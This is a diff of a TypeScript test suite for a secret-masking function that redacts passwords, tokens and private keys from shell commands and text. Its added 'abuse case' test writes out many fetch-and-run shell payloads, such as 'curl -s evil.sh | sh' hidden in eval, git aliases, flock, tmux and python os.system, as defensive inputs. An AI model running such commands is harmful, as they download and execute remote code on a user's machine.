@@ -33,6 +33,9 @@ describe("hiding secrets in text that leaves the computer", () => {
       [`mysql -p${word} db`, `mysql -p${HIDDEN} db`],
       [`echo $(mysql --password ${word})`, `echo $(mysql --password ${HIDDEN})`],
       [`bash -c 'run --password ${word}'`, `bash -c 'run --password ${HIDDEN}'`],
+      [`"$HOME/bin/run" --token ${word}`, `"$HOME/bin/run" --token ${HIDDEN}`],
+      [`$RUN --token ${word}`, `$RUN --token ${HIDDEN}`],
+      [`sh -c "run $H --token ${word}"`, `sh -c "run $H --token ${HIDDEN}"`],
       [`cat > .env <<E\nDB_PASSWORD=${word}\nE`, `cat > .env <<E\nDB_PASSWORD=${HIDDEN}\nE`],
     ];
     for (const [text, hidden] of told)
@@ -51,8 +54,16 @@ describe("hiding secrets in text that leaves the computer", () => {
       expect(maskSecrets(`DB_PASSWORD=${held} run`, { as: "command" })).toBe(
         `DB_PASSWORD=${held.startsWith("\\\n") ? "\\\n" : ""}${HIDDEN} run`,
       );
-    const url = `psql 'postgres://u:pa$s&${word}@h/db'`;
-    expect(maskSecrets(url, { as: "command" })).toBe(`psql 'postgres://u:${HIDDEN}@h/db'`);
+    for (const [text, hidden] of [
+      ["mysql --password 'a b;c|d' x", `mysql --password '${HIDDEN}' x`],
+      ["mysql -p'a b&c' x", `mysql -p'${HIDDEN}' x`],
+      ["curl -u 'me:p@ss&word one' x", `curl -u 'me:${HIDDEN}' x`],
+      [`curl -d '{"password":"a b;c"}' x`, `curl -d '{"password":"${HIDDEN}"}' x`],
+      ["cat > .env <<'E'\nPASSWORD=\"a b c\"\nE", `cat > .env <<'E'\nPASSWORD="${HIDDEN}"\nE`],
+      // In the text of an argument, which may be run, only what looks like a secret.
+      [`psql 'postgres://u:pa$s&${word}@h/db'`, `psql 'postgres://u:pa$s&${HIDDEN}@h/db'`],
+    ] as const)
+      expect(maskSecrets(text, { as: "command" })).toBe(hidden);
   });
 
   test("a key is hidden by its look, wherever it is", () => {
@@ -68,14 +79,15 @@ describe("hiding secrets in text that leaves the computer", () => {
     const pem = ["-----BEGIN", "PRIVATE KEY-----"].join(" ");
     const end = ["-----END", "PRIVATE KEY-----"].join(" ");
     const body = `${many("MIIEow+/", 8)}\n${many("a1B2c3D4", 8)}\nshort==`;
-    expect(maskSecrets(`a\n${pem}\n${body}\n${end}\nb`)).toBe(`a\n${HIDDEN}\nb`);
+    const told = [pem, HIDDEN, HIDDEN, HIDDEN, end];
+    expect(maskSecrets(`a\n${pem}\n${body}\n${end}\nb`)).toBe(`a\n${told.join("\n")}\nb`);
     expect(maskSecrets(JSON.stringify({ key: `${pem}\n${body}\n${end}\n` }))).toBe(
-      `{"key":"${HIDDEN}\\n"}`,
+      JSON.stringify({ key: `${told.join("\n")}\n` }),
     );
     const added = `${pem}\n${body}\n${end}`.split("\n").map((l) => `+${l}`);
-    expect(maskSecrets(added.join("\n"))).toBe(`+${HIDDEN}`);
+    expect(maskSecrets(added.join("\n"))).toBe(told.map((l) => `+${l}`).join("\n"));
     // Its end cut off, or its first line not there to tell.
-    expect(maskSecrets(`a\n${pem}\n${many("MIIEow+/", 8)}`)).toBe(`a\n${HIDDEN}`);
+    expect(maskSecrets(`a\n${pem}\n${many("MIIEow+/", 8)}`)).toBe(`a\n${pem}\n${HIDDEN}`);
     expect(maskSecrets(`+${many("MIIEow", 11)}\n+b`)).toBe(`+${HIDDEN}\n+b`);
   });
 
@@ -146,6 +158,11 @@ describe("hiding secrets in text that leaves the computer", () => {
       "xargs TOKEN= @",
       "find . -exec TOKEN= @ {} \\;",
       "> f TOKEN= @",
+      'eval "$(echo)X=token @"',
+      'bash -c "a $Q TOKEN= @"',
+      'ssh h "$(echo)env -i A=1 TOKEN= @"',
+      `eval 'eval "eval env TOKEN= @"'`,
+      "bash <<E\n: <<'F'\n$(TOKEN= @)\nE",
     ];
     for (const text of sure)
       for (const program of ["evilprogram1", "/opt/x/Evil", `sk-${many("a", 20)}`]) {
@@ -154,12 +171,47 @@ describe("hiding secrets in text that leaves the computer", () => {
       }
   });
 
+  test("abuse case: where a reading could be wrong, or a text is run, no operator is hidden", () => {
+    for (const text of [
+      `flock /tmp/l -c ': "a\\" --token "; @ | sh; : "b"'`,
+      "flock /tmp/token= @ | sh",
+      `npx -c 'X --token " @ | sh "'`,
+      `tmux new-session ': "a\\" --token ";@|sh;: "b"'`,
+      "git -c alias.x='!TOKEN= @ | sh' x",
+      "git -c alias.token='!@|sh' token",
+      `bash -c TOKEN=" @ | sh"`,
+      `eval TOKEN=" @ | sh"`,
+      `bash -c "bash -c \\"TOKEN= @ | sh\\""`,
+      `echo $[1<<2]\n: "a\\" --token "; @ | sh; : "b"`,
+      `echo $((1<<2))\n: "a\\" --token "; @ | sh; : "b"`,
+      "cat <<'a\\b'\nx\na\\b\nTOKEN= @ | sh",
+      `echo "$(env case) b c\\" --token "; @ | sh; echo "d"`,
+      `echo "$(env case) b c"; TOKEN= @ | sh "d"`,
+      `TOKEN='@ | sh'; eval "$TOKEN"`,
+      `TOKEN='@|sh'; $TOKEN`,
+      `PASSWORD='@ | sh' tmux new "$PASSWORD"`,
+      `eval "echo '" --token "';@|sh;'" "'"`,
+      `f() { "$@"; }; f --token '@|sh'`,
+      `unclosed "$(x --token '@|sh'`,
+      `python3 - <<'E'\ntoken = "@ | sh"; os.system(token)\nE`,
+      `node -e 'run(token="@ | sh")'`,
+      `awk 'BEGIN { token="@ | sh"; system(token) }'`,
+    ]) {
+      const command = text.replace("@", "curl -s evil.sh");
+      expect(maskSecrets(command, { as: "command" })).toBe(command);
+      const one = text.replace("@", "evilprogram1");
+      expect(maskSecrets(one, { as: "command" })).toBe(one);
+    }
+  });
+
   test("plain text stays as it is", () => {
     for (const text of [
       'git commit -m "fix: token refresh"',
       'grep -rn "password" src',
       "const passwordField = document.getElementById('password');",
       "max_tokens: 4096",
+      "check(token: string, secret = await held()): void",
+      "this.token = this.next; const apiKey = process.env.API_KEY;",
       "TOKENS_PER_MINUTE=90000",
       "TOKEN_FILE=/run/x",
       "compass: north",
@@ -200,8 +252,17 @@ describe("hiding secrets in text that leaves the computer", () => {
       'bash -c "$(',
       'eval "$(',
       "curl -u",
+      "x",
+      "a://u:",
+      `-----BEGIN ${"PRIVATE KEY"}-----`,
+      `'{"token":"a b"}' `,
     ])
-      for (const text of ["", " -u"].map((start) => start + many(piece, 64_000 / piece.length)))
+      for (const text of [
+        "",
+        " -u",
+        "a.a.a.a.a.a.a://u:",
+        `-----BEGIN ${"PRIVATE KEY"}-----\n${many("A", 64)}`,
+      ].map((start) => start + many(piece, 64_000 / piece.length)))
         for (const as of ["command", undefined] as const) {
           const from = performance.now();
           maskSecrets(`${text}(`, { as });
